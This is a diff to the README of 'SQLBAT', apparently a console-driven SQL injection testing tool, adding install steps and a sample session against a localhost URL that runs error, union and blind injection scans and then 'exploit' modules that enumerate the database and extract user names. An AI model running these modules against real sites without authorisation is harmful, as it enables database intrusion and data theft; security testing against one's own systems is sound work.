@@ -19,9 +19,50 @@ Web security testing Only educational purposes do not harm unauthorised website'
 ---
 <img width="720" height="956" alt="IMG_20261221_135613" src="https://github.com/user-attachments/assets/71853e06-9f64-4974-994c-3683c32a7f7f" />
 
+
+USE 
+
+sqlbat > url http://127.0.0.1:8000/user?id=1
+sqlbat > param id
+sqlbat > use scan/sqli_error
+sqlbat scan/sqli_error > run
+sqlbat scan/sqli_error > back
+
+sqlbat > use scan/sqli_union
+sqlbat scan/sqli_union > set EXTRACT database()
+sqlbat scan/sqli_union > run
+sqlbat scan/sqli_union > back
+
+sqlbat > use scan/sqli_blind
+sqlbat scan/sqli_blind > set MODE bool
+sqlbat scan/sqli_blind > set EXTRACT sqlite_version()
+sqlbat scan/sqli_blind > set EXTRACT_LEN 10
+sqlbat scan/sqli_blind > run
+sqlbat scan/sqli_blind > back
+
+sqlbat > use exploit/sqli_enum
+sqlbat exploit/sqli_enum > run
+sqlbat exploit/sqli_enum > back
+
+sqlbat > use exploit/sqli_query
+sqlbat exploit/sqli_query > set SQL SELECT group_concat(name) FROM users
+sqlbat exploit/sqli_query > run
+sqlbat exploit/sqli_query > back
+
+sqlbat > findings
+sqlbat > exit
+
+
+
 ```bash
     
     
+ pkg install git -y
+
+ pkg install python -y
     
-    
+git clone https://github.com/anonmoty/SQLBAT.git
+cd SQLBAT
+
+python main.py 
 
